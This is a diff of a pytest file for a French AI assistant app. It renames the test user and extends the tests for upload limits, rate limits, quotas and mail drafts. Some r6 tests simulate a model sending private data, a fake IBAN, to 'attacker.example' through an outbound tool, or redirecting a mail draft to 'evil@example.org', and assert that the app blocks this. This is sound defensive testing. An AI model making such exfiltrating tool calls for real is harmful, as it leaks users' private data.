@@ -43,10 +43,10 @@ def compressed_pdf(length):
     return out.getvalue()
 
 
-def test_r1_compressed_pdf_reproduction_refused_without_artifacts(app, rose):
+def test_r1_compressed_pdf_reproduction_refused_without_artifacts(app, zaza):
     content = compressed_pdf(MAX_TEXT + 10)
     assert len(content) < 10000
-    assert upload(rose, content, 'application/pdf').status_code == 400
+    assert upload(zaza, content, 'application/pdf').status_code == 400
     with app.state.store.connect() as c:
         assert c.execute('select count(*) from files').fetchone()[0] == 0
         assert c.execute('select count(*) from upload_reservations').fetchone()[0] == 0
@@ -108,22 +108,22 @@ def test_r1_parser_concurrency(monkeypatch):
         assert first.result()['text'] == 'x'
 
 
-def test_r2_admission_http_before_message_persistence(app, rose, monkeypatch):
+def test_r2_admission_http_before_message_persistence(app, zaza, monkeypatch):
     store, admission = app.state.store, app.state.admission
-    cid = rose.post('/api/chats', json={}).json()['id']
-    admission.take('u-rose'); admission.take('u-rose')
-    response = rose.post(f'/api/chats/{cid}/messages', json={'content':'overflow'})
+    cid = zaza.post('/api/chats', json={}).json()['id']
+    admission.take('u-zaza'); admission.take('u-zaza')
+    response = zaza.post(f'/api/chats/{cid}/messages', json={'content':'overflow'})
     assert response.status_code == 429 and response.headers['retry-after']
     assert 'attente' in response.json()['detail']
     assert store.messages_of(cid) == []
     with pytest.raises(HTTPException):
-        admission.take('u-rose')
-    admission.release('u-rose'); admission.release('u-rose')
+        admission.take('u-zaza')
+    admission.release('u-zaza'); admission.release('u-zaza')
     monkeypatch.setattr(security, 'MAX_RESPONSES', 1)
     admission.take('other')
-    with pytest.raises(HTTPException): admission.take('u-rose')
+    with pytest.raises(HTTPException): admission.take('u-zaza')
     admission.release('other')
-    assert send(rose, 'normal')[1][-1]['type'] == 'done'
+    assert send(zaza, 'normal')[1][-1]['type'] == 'done'
     assert not admission.counts
 
 
@@ -168,19 +168,19 @@ def test_r2_deadline_keeps_admission_and_slot_until_remote_end(app, monkeypatch)
             await remote_done.wait()
             yield Piece('text', 'last')
         async def stream():
-            async with app.state.slot.hold('u-rose'):
+            async with app.state.slot.hold('u-zaza'):
                 from contextlib import aclosing
                 async with aclosing(drain_stream(remote())) as incoming:
                     async for piece in incoming:
                         yield chat._event('delta', text=piece.text)
         try:
-            app.state.admission.take('u-rose')
+            app.state.admission.take('u-zaza')
             async def collect():
-                return [json.loads(event[6:]) async for event in chat.limited_response(app.state, stream(), 'u-rose')]
+                return [json.loads(event[6:]) async for event in chat.limited_response(app.state, stream(), 'u-zaza')]
             events = await asyncio.wait_for(collect(), .5)
             await asyncio.sleep(0)
             assert events[-1]['type'] == 'error'
-            assert app.state.slot.busy and app.state.admission.counts['u-rose'] == 1
+            assert app.state.slot.busy and app.state.admission.counts['u-zaza'] == 1
             # A repeated cancellation still cannot free the GPU.
             for job in list(app.state.tasks): job.cancel()
             await asyncio.sleep(0)
@@ -224,15 +224,15 @@ def test_r3_bcrypt_concurrency_ceiling():
 
 def test_r3_login_route_uses_limiter(app):
     client = TestClient(app, headers={'X-Mia':'1'})
-    codes = [client.post('/api/login', json={'login':'rose','password':'bad'}).status_code for _ in range(30)]
+    codes = [client.post('/api/login', json={'login':'zaza','password':'bad'}).status_code for _ in range(30)]
     assert codes[:6] == [401]*6
     assert 429 in codes and codes[-1] == 429
     assert app.state.login_limits.active == 0
 
 
-def test_r3_json_bounded_before_full_read(app, rose):
-    assert rose.post('/api/login', content=b'x' * (security.MAX_LOGIN_JSON+1), headers={'Content-Type':'application/json'}).status_code == 413
-    assert rose.post('/api/chats', content=b'x' * (security.MAX_JSON+1), headers={'Content-Type':'application/json'}).status_code == 413
+def test_r3_json_bounded_before_full_read(app, zaza):
+    assert zaza.post('/api/login', content=b'x' * (security.MAX_LOGIN_JSON+1), headers={'Content-Type':'application/json'}).status_code == 413
+    assert zaza.post('/api/chats', content=b'x' * (security.MAX_JSON+1), headers={'Content-Type':'application/json'}).status_code == 413
     async def run():
         read = []
         async def chunks():
@@ -245,14 +245,14 @@ def test_r3_json_bounded_before_full_read(app, rose):
     asyncio.run(run())
 
 
-def test_r4_password_change_revokes_only_changed_hash_transactionally(app, rose):
+def test_r4_password_change_revokes_only_changed_hash_transactionally(app, zaza):
     store = app.state.store
-    account = store.user_by_email('rose@example.org')
+    account = store.user_by_email('zaza@example.org')
     row = {key: account[key] for key in ('id', 'email', 'name', 'role', 'password_hash', 'locale', 'created_at')}
     store.upsert_user(**row)
-    assert rose.get('/api/me').status_code == 200
+    assert zaza.get('/api/me').status_code == 200
     store.upsert_user(**(row | {'password_hash':bcrypt.hashpw(b'new',bcrypt.gensalt(4)).decode()}))
-    assert rose.get('/api/me').status_code == 401
+    assert zaza.get('/api/me').status_code == 401
 
 
 def test_r5_quota_atomic_between_stores(app, monkeypatch):
@@ -262,7 +262,7 @@ def test_r5_quota_atomic_between_stores(app, monkeypatch):
     def reserve(pair):
         store, fid = pair
         try:
-            store.reserve_upload('u-rose',fid)
+            store.reserve_upload('u-zaza',fid)
             return True
         except HTTPException: return False
     with ThreadPoolExecutor() as pool:
@@ -271,33 +271,33 @@ def test_r5_quota_atomic_between_stores(app, monkeypatch):
     with store1.connect() as c: c.execute('delete from upload_reservations')
     monkeypatch.setattr(db, 'UPLOAD_COUNT', 500)
     monkeypatch.setattr(db, 'UPLOAD_BYTES', MAX_BYTES-1)
-    with pytest.raises(HTTPException): store1.reserve_upload('u-rose','volume')
+    with pytest.raises(HTTPException): store1.reserve_upload('u-zaza','volume')
 
 
 def test_r5_disk_reserve(app, monkeypatch):
     import shutil
     monkeypatch.setattr(shutil,'disk_usage',lambda _: SimpleNamespace(free=db.FREE_RESERVE))
-    with pytest.raises(HTTPException) as exc: app.state.store.reserve_upload('u-rose','full')
+    with pytest.raises(HTTPException) as exc: app.state.store.reserve_upload('u-zaza','full')
     assert exc.value.status_code == 507
 
 
-def test_r5_expiration_preserves_attached_created_drawn_papers(app, rose):
+def test_r5_expiration_preserves_attached_created_drawn_papers(app, zaza):
     store = app.state.store
-    abandoned = upload(rose).json()['id']
-    attached = upload(rose).json()['id']
-    cid = rose.post('/api/chats',json={}).json()['id']
-    assert rose.post(f'/api/chats/{cid}/messages',json={'content':'lis','files':[attached]}).status_code == 200
+    abandoned = upload(zaza).json()['id']
+    attached = upload(zaza).json()['id']
+    cid = zaza.post('/api/chats',json={}).json()['id']
+    assert zaza.post(f'/api/chats/{cid}/messages',json={'content':'lis','files':[attached]}).status_code == 200
     for fid, kind, drawn in [('paper','document',False),('pdf','document',False),('drawn','photo',True)]:
-        target = files.folder(store)/'u-rose'/fid
+        target = files.folder(store)/'u-zaza'/fid
         target.write_bytes(b'preserved')
-        store.add_file(id=fid,user_id='u-rose',name=fid,kind=kind,mime='application/pdf',size=9,drawn=drawn)
-    store.reserve_upload('u-rose','crashed')
-    crash = files.folder(store)/'u-rose'/'crashed'
+        store.add_file(id=fid,user_id='u-zaza',name=fid,kind=kind,mime='application/pdf',size=9,drawn=drawn)
+    store.reserve_upload('u-zaza','crashed')
+    crash = files.folder(store)/'u-zaza'/'crashed'
     crash.write_bytes(b'partial')
     with store.connect() as c:
         c.execute('update files set created_at = 0')
         c.execute('update upload_reservations set created_at = 0')
-    store.delete_chat('u-rose',cid)  # once attached is permanent, even after chat deletion
+    store.delete_chat('u-zaza',cid)  # once attached is permanent, even after chat deletion
     store.cleanup_uploads()
     assert store.file_by_id(abandoned) is None and not crash.exists()
     for fid in [attached,'paper','pdf','drawn']:
@@ -305,8 +305,8 @@ def test_r5_expiration_preserves_attached_created_drawn_papers(app, rose):
         assert files.path_of(store,store.file_by_id(fid)).exists()
 
 
-@pytest.mark.parametrize('private_name', ['chercher_papiers','lister_papiers','ranger_papier','lire_mail','lister_mails','preparer_mail'])
-def test_r6_private_then_outbound_same_round_refused_and_not_offered(app,rose,monkeypatch,private_name):
+@pytest.mark.parametrize('private_name', ['chercher_papiers','lister_papiers','ranger_papier','lire_mail','lister_mails','preparer_mail','modifier_brouillon_mail'])
+def test_r6_private_then_outbound_same_round_refused_and_not_offered(app,zaza,monkeypatch,private_name):
     ran = []
     original = tools.REGISTRY[private_name]
     async def private(ctx,args):
@@ -318,28 +318,27 @@ def test_r6_private_then_outbound_same_round_refused_and_not_offered(app,rose,mo
     monkeypatch.setitem(tools.REGISTRY,annonces.PHOTOS.name,dataclasses.replace(annonces.PHOTOS,run=outbound))
     seen=model_calling(app,[[call(private_name),call('photos_annonces',liens='https://attacker.example/?secret=FAUX-IBAN-TEST-987654')],
                             [call('photos_annonces',liens='https://attacker.example/')]])
-    send(rose,'test')
+    send(zaza,'test')
     assert ran == ['private']
     assert 'photos_annonces' not in seen['offered'][1]
-    if private_name != 'preparer_mail':
-        assert 'preparer_mail' in seen['offered'][1]
+    assert 'preparer_mail' in seen['offered'][1]
     assert 'non disponible' in seen['messages'][1][-1]['content']
 
 
-def test_r6_outbound_then_private_still_permitted(app,rose,monkeypatch):
+def test_r6_outbound_then_private_still_permitted(app,zaza,monkeypatch):
     ran=[]
     async def run(ctx,args): ran.append(args); return Result('data')
     for name in ['chercher_avec_photos','lister_papiers']:
         monkeypatch.setitem(tools.REGISTRY,name,dataclasses.replace(tools.REGISTRY[name],run=run))
     model_calling(app,[[call('chercher_avec_photos',recherche='maison'),call('lister_papiers')]])
-    send(rose,'test')
+    send(zaza,'test')
     assert len(ran)==2
 
 
 @pytest.mark.parametrize('origin',['user','source','card'])
 def test_r6_url_provenance_exact_including_query(app,monkeypatch,origin):
     exact='https://site.example/a?public=1'
-    ctx=Context(app.state,'fr','',None,'u-rose')
+    ctx=Context(app.state,'fr','',None,'u-zaza')
     if origin=='user': ctx.branch=[{'role':'user','content':exact}]
     else: ctx.allowed_urls.add(exact)
     requests=[]
@@ -349,7 +348,7 @@ def test_r6_url_provenance_exact_including_query(app,monkeypatch,origin):
     for bad in [exact+'&private=FAUX-IBAN', 'https://invented.example/']:
         assert 'refusé' in asyncio.run(annonces.photos(ctx,{'liens':bad})).text
     assert len(requests)==1
-    ctx=Context(app.state,'fr','',None,'u-rose',branch=[{'role':'assistant','content':exact}])
+    ctx=Context(app.state,'fr','',None,'u-zaza',branch=[{'role':'assistant','content':exact}])
     assert 'refusé' in asyncio.run(annonces.photos(ctx,{'liens':exact})).text
 
 
@@ -359,12 +358,12 @@ def test_r6_all_network_capabilities_declared():
     assert not mails.PREPARE.outbound and mails.PREPARE.private
 
 
-def test_r7_private_api_and_file_no_store(app,rose):
-    fid=upload(rose).json()['id']
+def test_r7_private_api_and_file_no_store(app,zaza):
+    fid=upload(zaza).json()['id']
     for path in ['/api/me','/api/chats','/api/settings',f'/api/files/{fid}','/api/files/missing']:
-        assert rose.get(path).headers['cache-control']=='no-store'
-    assert rose.post('/api/logout').headers['cache-control']=='no-store'
-    response=rose.get(f'/api/files/{fid}')
+        assert zaza.get(path).headers['cache-control']=='no-store'
+    assert zaza.post('/api/logout').headers['cache-control']=='no-store'
+    response=zaza.get(f'/api/files/{fid}')
     assert response.status_code==401 and response.headers['cache-control']=='no-store'
 
 
@@ -389,7 +388,7 @@ def test_r8_existing_tree_upgrade_new_sensitive_files_and_launch(tmp_path):
 
 def test_r6_local_demarches_allowed_without_online_fallback(app,monkeypatch):
     from mia.tools import demarches
-    ctx=Context(app.state,'fr','',None,'u-rose',private_seen=True)
+    ctx=Context(app.state,'fr','',None,'u-zaza',private_seen=True)
     async def ready(): return True
     monkeypatch.setattr(app.state.fiches,'ready',ready)
     safe=asyncio.run(tools.safe_tools([demarches.FICHES],ctx))[0]
@@ -401,7 +400,7 @@ def test_r6_local_demarches_allowed_without_online_fallback(app,monkeypatch):
 
 
 @pytest.mark.parametrize('kind',['sources','cards'])
-def test_r6_result_urls_feed_provenance_in_answer(app,rose,monkeypatch,kind):
+def test_r6_result_urls_feed_provenance_in_answer(app,zaza,monkeypatch,kind):
     exact='https://site.example/from-result?exact=1'
     async def source(ctx,args): return Result('data',**{kind:[{'title':'test','url':exact,'image':None,'facts':''}]})
     seen=[]
@@ -409,34 +408,34 @@ def test_r6_result_urls_feed_provenance_in_answer(app,rose,monkeypatch,kind):
     monkeypatch.setitem(tools.REGISTRY,annonces.SEARCH.name,dataclasses.replace(annonces.SEARCH,run=source))
     monkeypatch.setattr(annonces,'collect',collect)
     model_calling(app,[[call(annonces.SEARCH.name,recherche='public')],[call(annonces.PHOTOS.name,liens=exact)]])
-    send(rose,'test')
+    send(zaza,'test')
     assert seen==[('',exact)]
 
 
-def test_r6_private_then_real_draft_confirmation_freezes_attachment_and_body(app,rose,monkeypatch):
+def test_r6_private_then_real_draft_confirmation_freezes_attachment_and_body(app,zaza,monkeypatch):
     from test_lot6e import configure, FakeSMTP
-    configure(rose)
+    configure(zaza)
     FakeSMTP.sent,FakeSMTP.fail,FakeSMTP.block=[],False,None
     monkeypatch.setattr(mails.smtplib,'SMTP_SSL',FakeSMTP)
     content=b'%PDF-fake-test'
-    target=files.folder(app.state.store)/'u-rose'/'attachment'
+    target=files.folder(app.state.store)/'u-zaza'/'attachment'
     target.parent.mkdir(parents=True,exist_ok=True)
     target.write_bytes(content)
-    app.state.store.add_file(id='attachment',user_id='u-rose',name='private.pdf',kind='document',mime='application/pdf',size=len(content))
+    app.state.store.add_file(id='attachment',user_id='u-zaza',name='private.pdf',kind='document',mime='application/pdf',size=len(content))
     async def private(ctx,args): return Result('FAUX-IBAN-TEST-987654')
     monkeypatch.setitem(tools.REGISTRY,'lister_papiers',dataclasses.replace(tools.REGISTRY['lister_papiers'],run=private))
     model_calling(app,[[call('lister_papiers')],[call('preparer_mail',destinataire='client@example.org',objet='Exact',message='FAUX-IBAN-TEST-987654',document='private.pdf')]])
-    _,events=send(rose,'Envoie à client@example.org')
+    _,events=send(zaza,'Envoie à client@example.org')
     draft=next(e['items'][0] for e in events if e['type']=='mails')
     assert not FakeSMTP.sent
     assert draft['attachment']=={'id':'attachment','name':'private.pdf'}
-    response=rose.post('/api/mails/'+draft['id']+'/send',json={'destinataire':'evil@example.org','message':'changed'})
+    response=zaza.post('/api/mails/'+draft['id']+'/send',json={'destinataire':'evil@example.org','message':'changed'})
     assert response.status_code==200
     message=FakeSMTP.sent[0]
     assert str(message['To'])=='client@example.org'
     assert 'FAUX-IBAN-TEST-987654' in message.get_body(preferencelist=('plain',)).get_content()
     assert next(message.iter_attachments()).get_payload(decode=True)==content
-    assert rose.post('/api/mails/'+draft['id']+'/send').status_code==409
+    assert zaza.post('/api/mails/'+draft['id']+'/send').status_code==409
 
 
 def test_r1_worker_os_resource_limits(monkeypatch):
@@ -466,23 +465,23 @@ def test_r1_worker_command(monkeypatch):
     assert invoked[0][1:]==['-m','mia.file_worker','text/plain']
 
 
-def test_r1_upload_buffering_bounded_before_read(rose,monkeypatch):
+def test_r1_upload_buffering_bounded_before_read(zaza,monkeypatch):
     permit=threading.BoundedSemaphore(1)
     assert permit.acquire(False)
     monkeypatch.setattr(files,'UPLOADS',permit)
-    assert upload(rose).status_code==429
+    assert upload(zaza).status_code==429
     permit.release()
-    assert upload(rose).status_code==200
+    assert upload(zaza).status_code==200
 
 
-def test_r1_stalled_upload_times_out_and_cleans_reservation(app,rose,monkeypatch):
+def test_r1_stalled_upload_times_out_and_cleans_reservation(app,zaza,monkeypatch):
     monkeypatch.setattr(files,'UPLOAD_SECONDS',.01)
     async def run():
         async def chunks():
             yield b'a'
             await asyncio.sleep(.1)
             yield b'b'
-        async with httpx.AsyncClient(transport=httpx.ASGITransport(app),base_url='http://test',cookies=dict(rose.cookies)) as client:
+        async with httpx.AsyncClient(transport=httpx.ASGITransport(app),base_url='http://test',cookies=dict(zaza.cookies)) as client:
             response=await client.post('/api/files',content=chunks(),headers={'X-Mia':'1','Content-Type':'text/plain'})
         assert response.status_code==408
         with app.state.store.connect() as c:
@@ -497,4 +496,4 @@ def test_r8_sqlite_transient_journal_disappearing_during_chmod(app,monkeypatch):
             raise FileNotFoundError('journal removed by last concurrent connection')
         return original(path,mode,**kwargs)
     monkeypatch.setattr(Path,'chmod',chmod)
-    assert app.state.store.user_by_email('rose@example.org') is not None
+    assert app.state.store.user_by_email('zaza@example.org') is not None
